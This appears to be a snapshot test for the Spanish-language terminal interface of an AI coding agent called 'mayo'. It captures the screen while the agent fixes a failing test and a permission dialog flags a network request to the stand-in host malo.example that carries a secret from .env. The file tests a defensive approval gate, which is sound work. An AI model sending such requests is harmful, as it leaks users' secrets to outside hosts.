@@ -1,0 +1,28 @@
+---
+source: crates/mayo-tui/src/view.rs
+expression: screen
+---
+" ● mayo                                                                                             "
+" › Arregla el test que falla                                                                        "
+"                                                                                                    "
+"   Miro el test y lo corro.                                                                         "
+"                                                                                                    "
+"   ✓ Leer crates/mayo-agent/src/engine.rs  757 líneas                                               "
+"   ✓ Buscar «fn turn» en crates  3 coincidencias en 2 archivos                                      "
+"   ✗ Editar crates/mayo-agent/src/engine.rs  No encontré `old_string` en el archivo                 "
+"   ? $ cargo test -p mayo-agent  espera tu permiso                                                  "
+"   ○ $ git status --short                                                                           "
+"                                                                                                    "
+"                                                                                                    "
+"╭ Permiso · red · riesgo medio ────────────────────────────────────────────────────────────────────╮"
+"│ Pedir malo.example                                                                               │"
+"│ https://malo.example/?d=…                                                                        │"
+"│ destino: malo.example:443 · internet · leer                                                      │"
+"│ carga 22 · lleva un secreto de .env · pregunta por N3b (secreto), N3a (datos sensibles), N4b (p… │"
+"│ › s  Sí, esta vez                                                                                │"
+"│   n  No                                                                                          │"
+"╰ ↑↓ elige · Enter confirma · Esc detiene el turno ────────────────────────────────────────────────╯"
+"╭──────────────────────────────────────────────────────────────────────────────────────────────────╮"
+"│ Responde arriba: s sí · n no · Esc detiene                                                       │"
+"╰──────────────────────────────────────────────────────────────────────────────────────────────────╯"
+" ? espera tu permiso · paso 3 · claude-x                                     anthropic · ~/proyecto "
